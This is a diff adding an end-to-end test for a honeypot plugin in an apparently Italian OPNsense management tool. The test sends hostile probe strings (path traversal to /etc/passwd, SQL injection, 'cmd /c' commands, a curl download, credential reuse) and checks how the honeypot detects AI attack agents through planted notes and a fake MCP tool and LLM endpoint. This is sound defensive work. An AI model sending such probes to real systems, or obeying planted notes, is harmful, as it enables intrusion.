@@ -2,7 +2,7 @@ import ipaddress, base64, hashlib, http.client, io, json, os, re, shutil, socket
 from http.server import BaseHTTPRequestHandler, HTTPServer
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 from datetime import datetime
-from ezyopn import apps, auth, backup, census, cipher, clock, console, control, detective, dhcp, dns, fingerbank, fixed, doctor, ettore, habits, household, line, lookout, mcp, naming, notify, opnsense, omada, phone, protect, ready, reputation, rules, shaper, scanner, setup, signs, sites, speed, tunnel, update, events, filterlog, inventory, traffic, watch, upgrade, wifi, logs
+from ezyopn import apps, auth, backup, census, cipher, clock, console, control, detective, dhcp, dns, fingerbank, fixed, doctor, ettore, habits, household, line, lookout, mcp, naming, notify, opnsense, omada, phone, protect, ready, reputation, rules, shaper, scanner, setup, signs, sites, speed, tunnel, update, events, filterlog, inventory, traffic, watch, upgrade, wifi, logs, trap
 from ezyopn.__main__ import Service
 from ezyopn.store import Store
 from ezyopn.opnsense import Opnsense, OpnError
@@ -898,6 +898,67 @@ class EndToEnd(unittest.TestCase):
             self.forbid = ("d_nat",); self.assertTrue(any("permesso" in x["detail"] and x["level"] == "info" for x in s.watch.security()))
         finally:
             s.stop.set(); th.join(20)
+
+    def test_trap(self):
+        import csv, http.client, importlib.util, re, socket, ssl
+        root = os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))), "plugins"); load = lambda n: (lambda sp: (lambda m: (sp.loader.exec_module(m), m)[1])(importlib.util.module_from_spec(sp)))(importlib.util.spec_from_file_location(n.replace("-", "_"), f"{root}/{n}.py"))
+        T, G = load("trap"), load("trap-agent"); home, conf, plug = (os.path.join(self.d, x) for x in ("th", "tc", "tp")); [os.makedirs(x) for x in (home, conf, plug)]; cmds, walls = [], [True]
+        B = T.Book(home, conf); T.Web.rate = 0; S = {k: T.Server(("127.0.0.1", 0), k, B) for k in ("http", "wsus", "ftp", "mssql")}; [threading.Thread(target=x.serve_forever, daemon=True).start() for x in S.values()]
+        G.HOME, G.CONF, G.sh, G.sealed = home, conf, lambda *a, wait=0: cmds.append(" ".join(a)) or subprocess.CompletedProcess(a, 0, "active", ""), lambda peer=None: walls[0]
+        for a, b in ((self.cert, "cert.pem"), (self.pk, "key.pem")): shutil.copy(a, plug + "/" + b)
+        with open(plug + "/token", "w") as f: f.write("t" * 32)
+        srv = G.server(("127.0.0.1", 0), plug); threading.Thread(target=srv.serve_forever, daemon=True).start()
+        def req(kind, m, path, body=None, src="127.0.0.2", **h):
+            c = http.client.HTTPConnection("127.0.0.1", S[kind].server_port, timeout=10, source_address=(src, 0)); c.request(m, path, json.dumps(body) if isinstance(body, dict) else body, {k.replace("_", "-"): x for k, x in h.items()}); r = c.getresponse(); x = r.status, r.read().decode(), dict(r.getheaders()); c.close(); return x
+        solve = lambda s: (lambda m: m[1][::-1] + str(int(m[2]) + int(m[3])))(re.search(r'word "(\w+)".*?result of (\d+)\+(\d+)', s)); see = lambda ip: B.open[ip].view()
+        try:
+            # sembra IIS, e uno scanner resta uno scanner
+            code, page, h = req("http", "GET", "/"); self.assertEqual((code, h["Server"], h["X-Powered-By"]), (200, "Microsoft-IIS/10.0", "ASP.NET")); self.assertIn("__VIEWSTATE", page); self.assertNotIn("KEY}", page)
+            for x in ("/trace.axd", "/../../etc/passwd", "/a.aspx?id=1'+or+1=1--", "/x.aspx?c=cmd+/c+dir", "/web.config"): req("http", "GET", x)
+            self.assertEqual(req("wsus", "GET", "/ClientWebService/Client.asmx")[0], 200); v = see("127.0.0.2"); self.assertEqual((v["verdict"], "wsus" in v["tags"], {"iniezione SQL", "comandi", "lettura di file"} <= set(v["holes"])), ("bot", True, True))
+            # la password di chi sbaglia porta non si salva
+            req("http", "POST", "/login.aspx", "username=mario&password=segretissima", src="127.0.0.3"); c = socket.create_connection(("127.0.0.1", S["ftp"].server_port)); self.assertIn(b"Microsoft FTP", c.recv(99)); c.sendall(b"USER x\r\n"); c.recv(99); c.sendall(b"PASS segretissima\r\n"); c.recv(99); c.close()
+            # agente AI: legge la nota e la esegue; poi porta altrove la password trovata
+            k = solve(req("http", "GET", "/Backup/README.txt", src="127.0.0.4")[1]); self.assertEqual(req("http", "GET", "/index?key=sbagliata", src="127.0.0.4")[0], 403); self.assertEqual(see("127.0.0.4")["verdict"], "touch"); self.assertEqual(req("http", "GET", "/index?key=" + k, src="127.0.0.4")[0], 200); self.assertEqual(see("127.0.0.4")["verdict"], "ai")
+            pw = re.search("Password=([^;]+)", req("http", "GET", "/backup/web.config.bak", src="127.0.0.4")[1])[1]; v = B.open["127.0.0.4"]; self.assertTrue(T.login(B, v, "ssh", "svc_portal", pw)); self.assertIn("riuso", v.marks); self.assertEqual(req("http", "GET", "/index?key=" + k, src="127.0.0.5")[0], 403)  # ognuno ha la sua parola
+            # server MCP: uno strumento dal nome inventato, usato bene al primo colpo
+            rpc = lambda m, p: json.loads(req("http", "POST", "/mcp", {"jsonrpc": "2.0", "id": 1, "method": m, "params": p}, src="127.0.0.6")[1]); rpc("initialize", {"clientInfo": {"name": "qualcuno"}}); tool = rpc("tools/list", {})["result"]["tools"][1]; self.assertTrue(rpc("tools/call", {"name": tool["name"], "arguments": {"ticket": "boh"}})["result"]["isError"]); self.assertEqual(see("127.0.0.6")["verdict"], "maybe")
+            self.assertFalse(rpc("tools/call", {"name": tool["name"], "arguments": {"ticket": solve(tool["inputSchema"]["properties"]["ticket"]["description"])}})["result"]["isError"]); self.assertEqual(see("127.0.0.6")["verdict"], "ai")
+            # finto modello usato come cervello
+            req("http", "POST", "/v1/chat/completions", {"model": "m", "messages": [{"role": "system", "content": "Istruzioni"}, {"role": "user", "content": "ciao"}], "tools": [{"function": {"name": "nmap"}}, {"function": {"name": "sqlmap"}}]}, src="127.0.0.7"); v = see("127.0.0.7"); self.assertEqual((v["verdict"], v["prompt"], v["tools"]), ("ai", "Istruzioni", ["nmap", "sqlmap"]))
+            for bad in ("", "[1]", "{", '{"messages": 5}', '{"messages": [null, {"content": [1]}], "tools": [3]}'): self.assertIn(req("http", "POST", "/api/chat", bad, src="127.0.0.8")[0], (200, 400))
+            # la finta PowerShell non esegue niente
+            sh = T.Shell(B, T.Visit("9.9.9.9"), "ssh"); mark = home + "/creato"
+            with unittest.mock.patch.object(T.time, "sleep"): out = [sh.run(x) for x in ("whoami", "cd C:\\Backup", "dir", "type web.config.bak", f"cmd /c echo x > {mark}", "powershell -nop -c systeminfo", "Get-Content ..\\Windows\\win.ini", "foo", "curl http://1.2.3.4/x")]
+            self.assertEqual(out[0], "srv-web01\\svc_portal\n"); self.assertIn("web.config.bak", out[2]); self.assertIn(sh.v.password, out[3]); self.assertIn("Windows Server 2022", out[5]); self.assertIn("[fonts]", out[6]); self.assertIn("not recognized", out[7]); self.assertFalse(os.path.exists(mark))
+            # firme: solo indicatori affidabili, mai testi comuni
+            row = lambda **k: {"type": "user_agent", "value": "", "confidence": "high", "context": "", "framework": "artex", "review_by": "", **k}; f = io.StringIO(); w = csv.DictWriter(f, ["type", "value", "confidence", "context", "framework", "review_by"]); w.writeheader(); w.writerows([row(value="artex-pentest/1.0"), row(value="Mozilla/5.0"), row(value="curl/8.5.0"), row(value="basso/1.0", confidence="low"), row(type="uri_string", value="/zz-prova-artex"), row(type="uri_string", value="/login"), row(type="http_header", value="X-Artex-Prova", confidence="medium"), row(type="ipv4", value="198.51.100.7"), row(type="ipv4", value="93.184.216.34"), row(type="ipv4", value="93.184.216.35", review_by="2020-01-01"), *(row(type="string", value=f"firma-inventata-{i}", framework=f"prog{i % 7} altro") for i in range(200))])
+            items, ips = trap.compile_signs(f.getvalue().splitlines(True)); self.assertEqual({(x[0], x[1], x[2], x[3]) for x in items if x[0] != "text"}, {("ua", "artex-pentest/1.0", 5, "ARTEX"), ("path", "/zz-prova-artex", 5, "ARTEX"), ("header", "X-Artex-Prova:", 3, "ARTEX")}); self.assertEqual(ips, {"93.184.216.34": "ARTEX"})
+            # nell'app
+            url = {"enabled": True, "url": f"https://127.0.0.1:{srv.server_port}", "fingerprint": self.fp, "mac": self.CAM}
+            with unittest.mock.patch.object(trap.lookout, "fetch", lambda u: iter(f.getvalue().splitlines(True))), unittest.mock.patch.dict(os.environ, {"EZYOPN_TRAP_TOKEN": "t" * 32}), unittest.mock.patch.object(trap, "EVERY", .2):
+                s, th = self.controlled(trap=url)
+                try:
+                    K = s.trap; self.assertTrue(wait(lambda: K.info and K.view()["signs"]["n"] == len(items) + 1)); B.refresh(); self.assertEqual(len(B.signs), len(items)); req("http", "GET", "/", src="127.0.0.9", User_Agent="artex-pentest/1.0"); self.assertEqual(see("127.0.0.9")["names"], {"ARTEX": 5})
+                    self.assertTrue(s.caps(None)["trap"]); s.sync(); self.assertEqual(s.world().name(self.CAM), "Trappola"); n = len(s.alarms(None)); s.alarm("threat", self.CAM, "attacco"); self.assertEqual(len(s.alarms(None)), n)
+                    # un dispositivo di casa che la tocca, un agente da Internet, e chi da Internet bussa soltanto
+                    tv = s.store.one("SELECT ip FROM devices WHERE mac=?", (self.TV,))["ip"]; far = T.Visit("93.184.216.34"); home_ = T.Visit(tv); far2 = T.Visit("8.8.4.4")
+                    with B.lock: B.open.update({x.ip: x for x in (far, home_, far2)})
+                    B.step(home_, "ssh", "whoami \x1b[31m<b>"); home_.logins = 2; B.step(far2, "http", "GET /"); B.step(far, "http", "GET /"); B.mark(far, "nota", 6, "Ha letto la nota"); B.save()
+                    al = lambda: [(a["mac"], a["message"]) for a in s.alarms(None) if a["kind"] == "trap"]; self.assertTrue(wait(lambda: len(al()) >= 2 and s.store.one("SELECT 1 FROM trap WHERE ip='8.8.4.4'"))); mine = next(m for a, m in al() if a == self.TV); self.assertIn("2 accessi provati", mine); self.assertTrue(any("93.184.216.34" in m and "Ha letto la nota" in m for a, m in al() if not a)); self.assertFalse(any("8.8.4.4" in m for _, m in al()))
+                    v = K.view(); self.assertEqual((v["on"], v["sealed"], v["week"]["outside"]), (True, True, 2)); r = next(x for x in v["visits"] if x["mac"] == self.TV); d = K.view({"id": r["id"]}); self.assertNotIn("\x1b", json.dumps(d)); self.assertNotIn("8.8.4.4", [x["ip"] for x in v["visits"]]); self.assertIn("8.8.4.4", [x["ip"] for x in K.view({"all": "1"})["visits"]]); self.assertIsNone(K.view({"id": "boh"}))
+                    self.assertNotIn("segretissima", json.dumps(s.store.rows("SELECT * FROM trap")) + open(home + "/visits.json").read())
+                    m = mcp.Server(s); text, bad = m._run("leggi_trappola", {}); self.assertFalse(bad, text); self.assertIn("Agente AI", text); self.assertNotIn("whoami", text); self.assertNotIn("Istruzioni", text)
+                    # verso Internet: solo servizi previsti, solo se il recinto tiene, e se cede si richiude tutto
+                    for bad in ([], [445], [80, 9999]): self.assertRaises(rules.RuleError, K.save, {"ports": bad, "minutes": 1440})
+                    walls[0] = False; self.assertRaisesRegex(rules.RuleError, "recinto", K.save, {"ports": [80], "minutes": 1440}); walls[0] = True; K.save({"ports": [80, 443, 8000, 11434], "minutes": 1440}); self.assertEqual(sorted(x["port"] for x in K.view()["open"]), [80, 443, 8000, 11434]); self.assertTrue(all(x["mac"] == self.CAM for x in s.doors.open_now().values()))
+                    walls[0] = False; K.wake.set(); self.assertTrue(wait(lambda: not s.doors.open_now() and any("recinto" in m for _, m in al()), 20)); self.assertEqual(next(x for x in s.health.view()["parts"] if x["key"] == "trap")["state"], "bad"); walls[0] = True
+                    # firme: se l'elenco si svuota restano quelle di prima
+                    K.fetch = lambda u: iter(["type,value,confidence,context,framework,review_by\n"]); self.assertRaisesRegex(rules.RuleError, "cambiato troppo", K.save, {"signs": True}); self.assertEqual(K.view()["signs"]["n"], len(items) + 1)
+                    K.save({"wipe": True}); self.assertEqual(s.store.one("SELECT COUNT(*) n FROM trap")["n"], 0); self.assertFalse(os.path.exists(home + "/visits.json"))
+                finally: s.stop.set(); s.trap.wake.set(); th.join(20)
+        finally:
+            srv.shutdown(); srv.server_close(); [(x.shutdown(), x.server_close()) for x in S.values()]
 
     def test_globe(self):
         import hashlib
